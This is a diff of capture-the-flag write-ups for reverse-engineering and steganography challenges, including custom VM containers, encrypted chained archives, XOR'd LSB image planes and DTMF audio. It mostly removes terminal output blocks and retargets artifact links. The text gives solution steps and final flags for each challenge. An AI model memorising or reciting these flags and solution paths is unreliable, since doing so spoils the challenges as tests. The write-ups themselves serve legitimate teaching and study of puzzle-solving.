 Verified `decoded = (p1 ^ 0x9e, p0 ^ 0x75, p2 ^ 0x03)` against all 48 pairs in `ASMB`, finding 5 intentionally corrupted pairs (`0, 11, 22, 33, 44`) and 43 exact matches. Verified `0` bad instructions across `PROG`.
 
-*Output (dispatch-output.txt):*
-```text
-=== REVERSE VM EXECUTION ===
-Inverted instructions: 6500
-Frame magic: CV
-Payload length: 57
-Stored CRC32:     9a13a7a7
-Calculated CRC32: 9a13a7a7
-CRC32 verification: PASSED
-
-=== RECOVERED DISPATCH ===
-DISPATCH-9927B37413FDF6BD03939E75862524944384AA9E80D74667
-
-=== FIRST ARCHIVE RECORD ===
-SHAKE256 XOR: SUCCESS
-zlib decompression: SUCCESS
-Record magic: CVM4
-```
-
 - Screenshot: Vm Opcode Trace Verification (`./evidence/clockwork-requiem/02-vm-opcode-trace-verification.png`)
 
 ### Step 3: Recover export permutation, XOR mask, and opcode mapping from `TRCE`
 Computed the mode XOR `before[j] ^ export[k]` over all 100 traces to recover the bijective 80-cell export mapping, then tested isolated single-instruction effects on `unexport(export)` to obtain the exact 7-opcode bijection. Verified:
-
-*Output (Step Output):*
-```text
-TRCE exact match: 100/100
-   PROG op 3/4 with a==b: []
-```
 
 - Screenshot: Reverse Execution Dispatch (`./evidence/clockwork-requiem/03-reverse-execution-dispatch.png`)
 
 ### Step 4: Invert `PROG` on unexported `TERM` to recover initial dispatch
 Applied the inverse of all 6,500 instructions in reverse order:
 
-*Output (Step Output):*
-```text
-Initial frame repr: b'CV9DISPATCH-9927B37413FDF6BD03939E75862524944384AA9E80D74667\x9a\x13\xa7\xa7\x11\x94\xcb U\x80\x9e\xe8\xad\xb5\x9b\xe6\xae\xe1\xfe\xc9'
-   Magic OK! len=57, payload=b'DISPATCH-9927B37413FDF6BD03939E75862524944384AA9E80D74667'
-   CRC32 exp=9a13a7a7, got=9a13a7a7, match=True
-```
-
 - Screenshot: Terminal Archive Final Flag (`./evidence/clockwork-requiem/04-terminal-archive-final-flag.png`)
 
 ### Step 5: Build `ARCV` decryption helper (`arcv.py`)
 Created `arcv.py` to split `ARCV` into all 61 length-prefixed ciphertexts (`leftover=0`), decrypt any record given `(seq, prev_str)`, parse multiple `SPEC`/`DATA` TLV pairs from `CVM4`, and verify `answer_sha256` where provided.
 
-*Output (inspection-output.txt):*
-```text
-=== CLOCKWORK REQUIEM ===
-Magic: CVM3
-Size: 702333 bytes
-SHA256: a48dbf7198c211dc2ac7e5e0dde423b2548cd27104aecd218f4bb33dcd0923ff
-
-=== CVM3 CHUNK TABLE ===
-HEAD       383 bytes
-ASMB       288 bytes
-TRCE     17165 bytes
-PROG     19500 bytes
-TERM        80 bytes
-ARCI       418 bytes
-ARCV    664439 bytes
-Trailing bytes: 0
-
-=== VIRTUAL MACHINE ===
-Registers: 80 byte cells
-Instructions: 6500
-Arithmetic: modulo 256
-
-=== CHAINED ARCHIVE ===
-Encrypted records: 61
-Domain: CR
-Keystream: SHAKE256
-Compression: zlib
-```
-
 ### Step 6: Solve Records 1–41 individually and persist state
 Solved Records 1–41 sequentially (saving progress in `scratch/state.json` and writing per-record scripts `rec9.py`–`rec41.py`, plus C++ branch-and-bound helpers `qap.cpp` for Quadratic Assignment and `part.cpp` for balanced graph partitioning). Every intermediate unlock acted as an exact cryptographic checkpoint via `zlib` decompression.
-
-*Output (solver-output.txt):*
-```text
-=== TERMINAL ARCHIVE DECRYPTION ===
-Mode: recorded-checkpoint-assisted
-Source: recovered Record 60 answers
-Encrypted records: 61
-Target record: 61
-Domain: CR
-Keystream: SHAKE256
-
-=== RECORD 60 CHECKPOINT ===
-593|0,1,5,9,7,3,12,6,11,10,8,13,2,4,14
-10459
-
-Decompression: SUCCESS
-Payload length: 62
-SHA256: cc81b2a313dbba3118aa84b7413083fbae3b4491f50b7dfcd540bfdd169c9227
-
-=== FINAL FLAG ===
-BYPASS_CTF{clockwork_requiem_f38c7f1ac5e4b2e2c79f95b27d2120c6}
-```
 
 ### Step 7: Automate Records 42–60 with `auto_solve.py`
 Because Records 42–60 reuse the same puzzle families with fresh instances, all solved handlers were consolidated into `scratch/auto_solve.py` and executed iteratively against `state.json`. Two small handler additions (`Postfix Scriptorium` at Rec 43, `Blackout Timetable` / `Broken Telegraph` etc.
@@ -9402,29 +7794,6 @@ elif mode == "final":
     print(flag)
 ```
 
-*Output (Step Output):*
-```text
-Record 42: ['Projective Alphabet', 'Cipher Cages'] -> SOLVED 42!
-   Record 43: ['State Bus', 'Postfix Scriptorium'] -> SOLVED 43!
-   Record 44: ['Numbered Shares', 'Threefold Budget'] -> SOLVED 44!
-   Record 45: ['Column Cipher', 'Circular Multiplication'] -> SOLVED 45!
-   Record 46: ['Blackout Timetable', 'Broken Telegraph: Lost Codebook'] -> SOLVED 46!
-   Record 47: ['Calibration Film', 'Root Register'] -> SOLVED 47!
-   Record 48: ['Prism Matrix', 'Overlapping Export'] -> SOLVED 48!
-   Record 49: ['Reversible Loom', 'Latent Channel'] -> SOLVED 49!
-   Record 50: ['Feedback Alphabet', 'Lane Permutation'] -> SOLVED 50!
-   Record 51: ['Coupled Placement', 'Ghost Instrument: Coupled Sensors'] -> SOLVED 51!
-   Record 52: ['Spectrum Card', 'Polyform Foundry'] -> SOLVED 52!
-   Record 53: ['Feedback Cell', 'Affine Transport'] -> SOLVED 53!
-   Record 54: ['Fractional Press', 'Congruence Matrix'] -> SOLVED 54!
-   Record 55: ['Unglossed Register', 'Field of Mirrors'] -> SOLVED 55!
-   Record 56: ['Frozen Recurrence', 'Clockwork Oracle: Scrambled Register Bus'] -> SOLVED 56!
-   Record 57: ['Resonance Kernel', 'Sable Grammar: Fractured Dialects'] -> SOLVED 57!
-   Record 58: ['Quiet Carrier: Overlapping Frames', 'Nonlinear Parity'] -> SOLVED 58!
-   Record 59: ['Projection Calc', 'Differential Stream'] -> SOLVED 59!
-   Record 60: ['Single-Pass Itinerary', 'Serial Operators'] -> SOLVED 60!
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{clockwork_requiem_f38c7f1ac5e4b2e2c79f95b27d2120c6}
@@ -9446,7 +7815,7 @@ Deterministic verification across all Reverse Engineering stages recovered Clock
 ## Challenge Description
 > `Hollow_Automaton.cvm` is a custom `CVM3HEAD` container that embeds: 1. A primary 80-cell byte VM (`ASMB`, `TRCE`, `PROG`, `TERM`) whose initial state contains a CRC32-protected dispatch string. 2.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/hollow%20automation)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Reverse%20Engineering/hollow%20automation/Hollow_Automaton.cvm)
 
 ## Triage & Core Vulnerability Summary
 `Hollow_Automaton.cvm` is a custom `CVM3HEAD` container that embeds: 1. A primary 80-cell byte VM (`ASMB`, `TRCE`, `PROG`, `TERM`) whose initial state contains a CRC32-protected dispatch string. 2. A 55-record chained archive (`ARCI` manifest and `ARCV` ciphertext stream). Records 1–54 each decrypt to a `zlib`-compressed multi-TLV `CVM4` bundle containing two `SPEC`/`DATA` puzzle pairs; record 55 decrypts directly to the UTF-8 flag.
@@ -9458,11 +7827,6 @@ Parsing `Hollow_Automaton.cvm` yielded the following section layout: End offset 
 ## Chronological Investigation & Execution
 ### Step 1: Solve record 21 (`Feedback Cell` / `Mutual Preference`)
 - Verified `Feedback Cell` answer `43821` against `answer_sha256`. - Enumerated all stable bijections for the 9×9 `Mutual Preference` instance (`3` found), yielding unique minimum-cost vector:
-
-*Output (Step Output):*
-```text
-2203|2,1,7,3,6,4,8,5,0
-```
 
 - Screenshot: Cvm3 Container Inspection (`./evidence/hollow-automation/01-cvm3-container-inspection.png`)
 
@@ -9481,12 +7845,6 @@ def unwrap_record(seq, previous, arcv_list=None):
     raw = zlib.decompress(pt_comp)
     items = parse_cvm4(raw)
     return items
-```
-
-*Output (Step Output):*
-```text
-cost=6493 count=1 nodes=433
-     7,8,5,2,9,1,3,10,6,0,4
 ```
 
 - Screenshot: Recovered Solver And Answers (`./evidence/hollow-automation/02-recovered-solver-and-answers.png`)
@@ -9514,7 +7872,7 @@ Deterministic verification across all Reverse Engineering stages recovered Hollo
 ## Challenge Description
 > The control unit from Jackson’s old gate has stopped responding to its operators. Its surviving diagnostics include examples of the controller interpreting unfamiliar instructions. Tommy believes the device stored more than the usual entry and exit records; restoring its intended program behavior may reveal what it remembered.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/jackson%20gatekeeper)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Reverse%20Engineering/jackson%20gatekeeper/Jackson_Gatekeeper.bin)
 
 ## Triage & Core Vulnerability Summary
 `Jackson_Gatekeeper.bin` is a `JGATE4` container combining: 1. A 16-bit stack-and-register VM bytecode stream (`7,200` bytes) split across 5 modules / 20 programs, where each module has its own unknown permutation of 16 opcodes (`PUSH`, `LOAD`, `SAVE`, `ADD`, `SUB`, `XOR`, `AND`, `OR`, `ROT`, `DUP`, `SWAP`, `DROP`, `MUL`, `NEG`, `SELECT`, `JNZ`). 2. A 21-page encrypted notebook (`notebook.pages`). Pages 1–20 are single-puzzle JSON payloads verified by per-page SHA-256; page 21 is the literal flag.
@@ -9531,11 +7889,6 @@ Inspecting the header revealed: - Magic bytes `4a 47 41 54 45 34 00` (`JGATE4\x0
 
 ### Step 2: Initial Observations
 Inspecting the header revealed: - Magic bytes `4a 47 41 54 45 34 00` (`JGATE4\x00`), followed by a little-endian `uint32` length (`215,872`).
-
-*Output (Terminal Output 1):*
-```text
-36a03859e1ba77603d20912c10459768954a942d8751f89c2588959d49616e21
-```
 
 - Screenshot: Vm Token Recovery (`./evidence/jackson-gatekeeper/02-vm-token-recovery.png`)
 
@@ -9599,7 +7952,7 @@ Deterministic verification across all Reverse Engineering stages recovered Jacks
 ## Challenge Description
 > Inside a deserted Pittsburgh checkpoint, an old FEDRA controller survived long after its operators disappeared. Its memory contains unfamiliar instructions, diagnostic traces and several recorded program states. The controller seems to have been used for something beyond ordinary checkpoint operations.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/pittsburgh%20checkpoint)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Reverse%20Engineering/pittsburgh%20checkpoint/Pittsburgh_Checkpoint.cvm)
 
 ## Triage & Core Vulnerability Summary
 `Pittsburgh_Checkpoint.cvm` is a multi-stage container wrapping three nested layers of custom virtual machines and cryptographic/algorithmic puzzles: 1. **Layer 1 (`CVM9`)**: Nine independent 16-bit register VM modules, each with permuted physical registers and opcodes. Recovering each module's register and opcode mappings, executing all 27 embedded programs, and hashing their terminal states derives a key to decrypt an embedded `CVM3` image. 2.
@@ -9617,44 +7970,15 @@ Reverse Engineering (Category Label Unavailable in Prompt)
 ### Step 2: 1. Pittsburgh Checkpoint
 **Points:** 150 **Author:** jasuskixd
 
-*Output (Terminal Output 1):*
-```text
--rw-r--r-- 1 gulshan-yadav gulshan-yadav 522128 Dec 27 19:42 .../media_1798380722508_f25e2b7b.cvm
-.../media_1798380722508_f25e2b7b.cvm: data
-```
-
 - Screenshot: Extracted Cvm3 Verification (`./evidence/pittsburgh-checkpoint/02-extracted-cvm3-verification.png`)
 
 ### Step 3: Challenge Overview
 `Pittsburgh_Checkpoint.cvm` is a multi-stage container wrapping three nested layers of custom virtual machines and cryptographic/algorithmic puzzles: 1.
 
-*Output (Terminal Output 2):*
-```text
-Magic: b'CVM9', size: 522128
-Title: 'Pittsburgh Checkpoint', format: 'CVM9 fabricated 16-bit register controller, no executable system calls'
-Bytecode len: 15552, ciphertext len: 300938
-Programs executed: 27
-Computed token: 2b8810c49ae0c9006777d5cf3a5b588e5004806e125e67a5b79ff304282f1de2
-Decrypted size: 304122 (expected 304122)
-SHA256 match: True (ff38d8f1565bdfe6aab97fc8d312244dd4bdb5365c46619f3c4934266c962aca)
-Saved to .../scratch/extracted_Pittsburgh_Checkpoint.cvm
-First 64 bytes: b'CVM3HEAD\x00\x00\x01\x7fCV3; 80 unsigned byte cells; mod 256.\nASMB: logical['
-```
-
 - Screenshot: Original Dispatch Verification (`./evidence/pittsburgh-checkpoint/03-original-dispatch-verification.png`)
 
 ### Step 4: Initial Observations
 Inspecting the uploaded file revealed a 522,128-byte binary starting with the magic `CVM9`, followed by a 4-byte little-endian header length (`0x0003233e` = `205630` bytes) and a UTF-8 JSON header describing: - `format`: `CVM9 fabricated 16-bit register...
-
-*Output (Terminal Output 3):*
-```text
-Mismatch at  0: L=(0, 50, 11) P=(182, 168, 202) xors=(ca,84,a3)
-Mismatch at 11: L=(1, 7, 61) P=(51, 197, 203) xors=(ca,34,f8)
-Mismatch at 22: L=(5, 71, 51) P=(195, 160, 207) xors=(ca,84,93)
-Mismatch at 33: L=(2, 22, 45) P=(146, 213, 223) xors=(dd,84,f8)
-Mismatch at 44: L=(6, 35, 32) P=(167, 216, 203) xors=(cd,84,f8)
-Total pairs: 48
-```
 
 - Screenshot: Original Final Flag (`./evidence/pittsburgh-checkpoint/04-original-final-flag.png`)
 
@@ -9709,7 +8033,7 @@ Deterministic verification across all Reverse Engineering stages recovered Pitts
 ## Challenge Description
 > A crate of papers came with a mechanical computer: a 5×6 bed of interchangeable geared parts, driven by a single plunger and a wind-up spring. The machine itself is gone — but someone rebuilt it in software. The attached program is the machine.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/the%20machine%20that%20never%20ran)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Reverse%20Engineering/the%20machine%20that%20never%20ran/the-machine)
 
 ## Triage & Core Vulnerability Summary
 The provided binary simulates a 5×6 grid of rotating mechanical gears (`B`, `L`, `F`, `X`, and empty `.` cells). On each turn, a plunger strikes cell `(2, 0)` on its left face (`d = 3`), propagating pulses through connected gear ports and rotating each visited gear. After 7 turns, the user must supply the final 5×6 orientation grid (digits `0`–`3` and `.` for empty cells) to receive the flag.
@@ -9727,62 +8051,15 @@ Running `file` on the attached binary identified it as a small, statically linke
 ### Step 2: Challenge Overview
 The provided binary simulates a 5×6 grid of rotating mechanical gears (`B`, `L`, `F`, `X`, and empty `.` cells). On each turn, a plunger strikes cell `(2, 0)` on its left face (`d = 3`), propagating pulses through connected gear ports and rotating each...
 
-*Output (Terminal Output 1):*
-```text
-THE MACHINE THAT NEVER RAN
-
-The tray was set up and never wound. Starting positions:
-
-000231
-223222
-12032.
-223123
-3033.0
-
-The plunger strikes cell (2,0) on its marked face, once per turn.
-Wind the spring 7 turns and let it run down.
-Enter the resting tray: 5 lines of 6 characters (keep '.' for empty cells).
-
-incorrect
-```
-
 - Screenshot: Embedded Gear Layout (`./evidence/the-machine-that-never-ran/02-embedded-gear-layout.png`)
 
 ### Step 3: Initial Observations
 Running `file` on the attached binary identified it as a small, statically linked, stripped 64-bit x86-64 ELF executable (26,712 bytes).
 
-*Output (Terminal Output 2):*
-```text
-100331
-301132
-22303.
-222210
-3010.0
-```
-
 - Screenshot: Simulation And Final Flag (`./evidence/the-machine-that-never-ran/03-simulation-and-final-flag.png`)
 
 ### Step 4: Technical Analysis
 1. **Entry point and `main` (`0x1002d90` / `0x1002dd0`)**: - The starting orientations `rot[5][6]` are copied from `.rodata` (`0x1000330`–`0x100039f`) into `.bss` (`0x10085b0`–`0x100861f`), with `0x1008620` zeroed.
-
-*Output (Terminal Output 3):*
-```text
-THE MACHINE THAT NEVER RAN
-
-The tray was set up and never wound. Starting positions:
-
-000231
-223222
-12032.
-223123
-3033.0
-
-The plunger strikes cell (2,0) on its marked face, once per turn.
-Wind the spring 7 turns and let it run down.
-Enter the resting tray: 5 lines of 6 characters (keep '.' for empty cells).
-
-BYPASS_CTF{the_machine_that_never_ran_remembers_who_moved_first}
-```
 
 ### Step 5: Solution Walkthrough
 1. **Inspect binary format and initial behavior**: Checked file metadata with `ls`/`file` and ran the binary to capture the starting orientation tray and task description.
@@ -9942,7 +8219,7 @@ Pre-main Constructors & Silent Anti-Debug: Always inspect .init_array constructo
 ## Challenge Description
 > The quarantine ward was abandoned before its final patients could be evacuated. Four radiographs remained in the archive, alongside an unfamiliar transmission. The last researcher left behind a note: "The vocabulary is not on any single plate. Ignore what the eye can see.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Breath%20We%20Lost)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Steganography/Breath%20We%20Lost/The_Breath_We_Lost.zip)
 
 ## Triage & Core Vulnerability Summary
 This challenge combines multi-image LSB (least significant bit) steganography with a substitution cipher. Four seemingly ordinary radiograph PNG images hide a shared binary image across their combined LSB planes when combined via bitwise XOR. That hidden image provides a case-sensitive, 3-letter-token-to-character lexicon used to decode the given transmission into the flag.
@@ -9957,20 +8234,6 @@ The zip contents were listed and extracted into `extracted/` to examine the four
 
 ```bash
 unzip -l media_1798307069380_6f485163.zip && mkdir -p extracted && unzip -o media_1798307069380_6f485163.zip -d extracted && ls -la extracted
-```
-
-*Output (Step Output):*
-```text
-Archive:  media_1798307069380_6f485163.zip
-     Length      Date    Time    Name
-   ---------  ---------- -----   ----
-      800561  2026-12-24 19:13   Patient_01.png
-      794010  2026-12-24 19:13   Patient_02.png
-      802230  2026-12-24 19:13   Patient_03.png
-      799505  2026-12-24 19:13   Patient_04.png
-         405  2026-12-24 19:13   SHA256SUMS.txt
-   ---------                     -------
-     3196711                     5 files
 ```
 
 - Screenshot: Archive And Integrity (`./evidence/breath-we-lost/01-archive-and-integrity.png`)
@@ -9991,18 +8254,6 @@ python3 -c "
    for i, a in enumerate(arrs, 1):
        print(f'Patient_0{i} shape={a.shape}, dtype={a.dtype}, min={a.min()}, max={a.max()}')
    "
-```
-
-*Output (Step Output):*
-```text
-Patient_01: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_02: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_03: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_04: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_01 shape=(1024, 1024, 3), dtype=uint8, min=8, max=189
-   Patient_02 shape=(1024, 1024, 3), dtype=uint8, min=6, max=193
-   Patient_03 shape=(1024, 1024, 3), dtype=uint8, min=7, max=191
-   Patient_04 shape=(1024, 1024, 3), dtype=uint8, min=6, max=195
 ```
 
 - Screenshot: Xor Bit Plane Analysis (`./evidence/breath-we-lost/02-xor-bit-plane-analysis.png`)
@@ -10036,41 +8287,10 @@ python3 -c "
    "
 ```
 
-*Output (Step Output):*
-```text
-Patient_01: R!=G: 0, R!=B: 0, G!=B: 0
-   Patient_02: R!=G: 0, R!=B: 0, G!=B: 0
-   Patient_03: R!=G: 0, R!=B: 0, G!=B: 0
-   Patient_04: R!=G: 0, R!=B: 0, G!=B: 0
-   XOR bit 0: mean=0.034822, unique_per_channel=[[1012063, 36513], [1012063, 36513], [1012063, 36513]]
-   XOR bit 1: mean=0.500202, unique_per_channel=[[524076, 524500], [524076, 524500], [524076, 524500]]
-   XOR bit 2: mean=0.500975, unique_per_channel=[[523266, 525310], [523266, 525310], [523266, 525310]]
-   XOR bit 3: mean=0.498723, unique_per_channel=[[525627, 522949], [525627, 522949], [525627, 522949]]
-   XOR bit 4: mean=0.501333, unique_per_channel=[[522890, 525686], [522890, 525686], [522890, 525686]]
-   XOR bit 5: mean=0.480874, unique_per_channel=[[544343, 504233], [544343, 504233], [544343, 504233]]
-   XOR bit 6: mean=0.371066, unique_per_channel=[[659485, 389091], [659485, 389091], [659485, 389091]]
-   XOR bit 7: mean=0.194749, unique_per_channel=[[844367, 204209], [844367, 204209], [844367, 204209]]
-   Saved xor_lsb images
-```
-
 - Screenshot: Recovered Quarantine Lexicon (`./evidence/breath-we-lost/03-recovered-quarantine-lexicon.png`)
 
 ### Step 4: Read the recovered lexicon image
 Inspecting `xor_lsb_r.png` revealed the **Quarantine Field Lexicon** image (`CASE 04 | TOKEN = SYMBOL | CASE SENSITIVE`) containing the complete token-to-character mapping and the instruction: *"READ LEFT TO RIGHT. ONE TOKEN, ONE CHARACTER.
-
-*Output (Terminal Output 1):*
-```text
-Archive:  media_1798307069380_6f485163.zip
-     Length      Date    Time    Name
-   ---------  ---------- -----   ----
-      800561  2026-12-24 19:13   Patient_01.png
-      794010  2026-12-24 19:13   Patient_02.png
-      802230  2026-12-24 19:13   Patient_03.png
-      799505  2026-12-24 19:13   Patient_04.png
-         405  2026-12-24 19:13   SHA256SUMS.txt
-   ---------                     -------
-     3196711                     5 files
-```
 
 - Screenshot: Transmission Decoding And Flag (`./evidence/breath-we-lost/04-transmission-decoding-and-flag.png`)
 
@@ -10101,38 +8321,6 @@ python3 -c "
    "
 ```
 
-*Output (Step Output):*
-```text
-Token count: 30
-    1: bat -> B
-    2: yak -> Y
-    3: pin -> P
-    4: ape -> A
-    5: sun -> S
-    6: sun -> S
-    7: rut -> _
-    8: cup -> C
-    9: tin -> T
-   10: fin -> F
-   11: den -> {
-   12: elm -> e
-   13: net -> n
-   14: dew -> d
-   15: urn -> u
-   16: rag -> r
-   17: elm -> e
-   18: rut -> _
-   19: ash -> a
-   20: net -> n
-   21: dew -> d
-   22: rut -> _
-   23: sap -> s
-   24: urn -> u
-   25: rag -> r
-   26: vet -> v
-   27: ivy -> i
-```
-
 ## Verified Flag
 ```text
 BYPASS_CTF{endure_and_survive}
@@ -10154,7 +8342,7 @@ Deterministic verification across all Steganography stages recovered Breath We L
 ## Challenge Description
 > `Dead_Air_Hymn.wav` is a multi-layer steganographic and cryptographic container. It embeds: 1. An initial dispatch seed encoded as differential stereo DTMF packets protected by column-interleaved Hamming(7,4) FEC, framing sync markers...
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Dead%20Air%20Hymn)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Steganography/Dead%20Air%20Hymn/Dead_Air_Hymn.wav)
 
 ## Triage & Core Vulnerability Summary
 `Dead_Air_Hymn.wav` is a multi-layer steganographic and cryptographic container. It embeds: 1. An initial dispatch seed encoded as differential stereo DTMF packets protected by column-interleaved Hamming(7,4) FEC, framing sync markers (`DABCA1`), and CRC verification (documented via `nrly` chunk; recovered prior to this session as `DISPATCH-E02E116A84FBD5D1175F53FBC32DDDEB1A55AD55EF66B762`). 2. A 55-record encrypted archive stored in the low nibbles of little-endian 16-bit samples inside a custom RIFF chunk (`nARC`), indexed by JSON metadata in the `nIDX` chunk.
@@ -10170,25 +8358,8 @@ Parsed `fmt `, `nrly`, `data`, `nIDX`, and `nARC` chunks from `Dead_Air_Hymn.wav
 ### Step 2: Extract all 55 ciphertexts and confirm exact framing
 Implemented `extract_records()` and `decrypt_record()` in `arc.py` and verified exact consumption of all `1,176,213` reconstructed bytes (`0` leftover bytes).
 
-*Output (Terminal Output 1):*
-```text
-seed = b"DH" + struct.pack(">I", seq) + prev_str.encode("utf-8")
-   keystream = SHAKE256(seed).digest(len(ciphertext))
-```
-
 ### Step 3: Independently reproduce Records 1–18 from the dispatch seed
 Using `DISPATCH-E02E116A84FBD5D1175F53FBC32DDDEB1A55AD55EF66B762` (recovered in the prior session from the differential DTMF stream), solved Records 1–18 sequentially via `solve_01.py`–`solve_18.py`, confirming each matched handoff checkpoints (e.g., Record 3 initial cell `60789`, Record 6 prime `65543`, Record 7 QAP optimum `7272`,...
-
-*Output (Terminal Output 2):*
-```text
-Item 0: 7,3
-Item 1 cost: 165 ops len: 102
-
-===========================================
-FINAL FLAG (RECORD 55):
-'BYPASS_CTF{dead_air_hymn_1d946854842a069aa56e4dec90da72fb}'
-===========================================
-```
 
 ### Step 4: Solve Record 19 and resolve the Record 20 decryption failure
 - Instrumented Records 18, 19, and 20 key derivation to confirm `decrypt_record()` matched `nIDX` literally (`b"DH" || u32be(seq) || prev_utf8`). - Audited all 35 stations in `Relative Datum` against the recovered global frame transforms: - `true (17): S00,S05,S06,S07,S08,S13,S15,S20,S21,S22,S23,S24,S25,S28,S30,S33,S34` - `false (15):...
@@ -10265,7 +8436,7 @@ Deterministic verification across all Steganography stages recovered Dead Air Hy
 ## Challenge Description
 > An abandoned radio station breaks years of silence. Its final transmission carries a message from someone long presumed dead.
 
-File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Nocture%20Relay)
+File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/blob/main/artifacts/Steganography/Nocture%20Relay/Nocturne_Relay.wav)
 
 ## Triage & Core Vulnerability Summary
 `Nocturne_Relay.wav` is a stereo 8000 Hz PCM WAV container embedding two custom metadata chunks (`nrly`, `nIDX`) and a 6.86 MB payload chunk (`nARC`). Solving the challenge requires two stages: 1. **Stage 1 (`NR2` DTMF Relay):** Decode a clock-stretched, differential-stereo DTMF transmission inside the `data` chunk using a 16-tone pilot, alternating symbol durations, and column-major Hamming(7,4) FEC to recover a `DISPATCH-...` seed token. 2. **Stage 2 (`NRC4` Chained Archive):** Extract 61 encrypted records from the low nibbles of little-endian `u16` samples in the `nARC` chunk.
@@ -10283,44 +8454,15 @@ File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree
 ### Step 2: Challenge Overview
 `Nocturne_Relay.wav` is a stereo 8000 Hz PCM WAV container embedding two custom metadata chunks (`nrly`, `nIDX`) and a 6.86 MB payload chunk (`nARC`). Solving the challenge requires two stages: 1.
 
-*Output (Terminal Output 1):*
-```text
-RIFF (little-endian) data, WAVE audio, Microsoft PCM, 16 bit, stereo 8000 Hz
-channels: 2 sampwidth: 2 framerate: 8000 nframes: 421695 duration: 52.711875
-min/max/mean/std: -13267 13173 20.383964713833457 4712.885645870452
-```
-
 - Screenshot: Dtmf Dispatch Recovery (`./evidence/nocturne-relay/02-dtmf-dispatch-recovery.png`)
 
 ### Step 3: Initial Observations
 1. Audio format inspection via `file` and `wave`: 2. Channel comparison showed Left and Right are not identical (`L==R? False`, `max|L-R|: 9274`). 3. Parsing the RIFF container revealed three non-standard chunks alongside `fmt ` and `data`: 4.
 
-*Output (Terminal Output 2):*
-```text
-File size: 8549346
-Header: b'RIFF\xdas\x82\x00WAVE' RIFF size: 8549338
-Chunk b'fmt ' at 12, size 16, next=36
-Chunk b'nrly' at 36, size 256, next=300
-Chunk b'data' at 300, size 1686780, next=1687088
-Chunk b'nIDX' at 1687088, size 497
-Chunk b'nARC' at 1687594, size 6861744
-Total chunks: 5, end pos: 8549346, file size: 8549346
-```
-
 - Screenshot: Archive Payload Verification (`./evidence/nocturne-relay/03-archive-payload-verification.png`)
 
 ### Step 4: Technical Analysis
 - **Differential Stereo & Clock Stretch (Stage 1):** Taking `S = (L - R) / 2` cancels common-mode decoy tones. FFT peak analysis across the file showed every DTMF frequency was scaled by approximately `0.97561` (`1 / 1.025`), indicating a `1.025×`...
-
-*Output (Terminal Output 3):*
-```text
-Pilot unique keys: 16
-Keymap grid (row x col):
-  row 0 : ['0', '8', '7', '1']
-  row 1 : ['A', '2', 'F', '4']
-  row 2 : ['3', 'C', 'E', '5']
-  row 3 : ['9', '6', 'B', 'D']
-```
 
 - Screenshot: Recovered Archive Checkpoints (`./evidence/nocturne-relay/04-recovered-archive-checkpoints.png`)
 
@@ -10462,23 +8604,6 @@ if arr.shape[2] >= 3:
             print("  top vals:", [(int(vals[k]), int(cnts[k])) for k in order])
 ```
 
-*Output (decrypt_flag.log):*
-```text
-��N e w   b e s t   v a l i d   e n e r g y :   1 2 5   ( r e s t a r t = 1 8 ) 
- 
- 
- 
- = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = 
- 
- S H A - 2 5 6   V E R I F I E D ! !   F L A G   D E C R Y P T E D : 
- 
- B Y P A S S _ C T F { 0 n 3 _ p 3 b b l 3 _ 0 7 h 3 r _ w 4 y _ 7 0 _ v 1 c 7 0 r y } 
- 
- = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = = 
- 
- 
-```
-
 ### Step 2: Step-by-Step Technical Walkthrough
 3.1 Workspace Triage, Stone Normalization & Hamming(15,11) Edges In D:\CTF\BypassCTF\brick_tax\, SOLVED_xor.png isolates the 240×240 tile region at pixel offset (56, 72) in 4 grayscale levels (0, 85, 170, 255 -> 0..3), while top_text.png (upscaled 6× nearest-neighbor) preserves...
 
@@ -10532,35 +8657,6 @@ for (a, b), cnt in zip(u, c):
 print("\nMin/max of R, G, B relative to (R+G+B)/3 or G:")
 print("G - R unique:", np.unique(G - R))
 print("G - B unique:", np.unique(G - B))
-```
-
-*Output (find_flag.log):*
-```text
-��T a r g e t   M I N _ C O S T   =   3 4 0 0 3 7 
- 
-     p e r m = ( 0 ,   1 ,   2 ,   3 ) :   l b 0 = 3 3 5 8 3 4   ( t a r g e t = 3 4 0 0 3 7 ) 
- 
-         d o n e   p e r m = ( 0 ,   1 ,   2 ,   3 ) :   n o d e s = 2 5 5 5   f o u n d = F a l s e 
- 
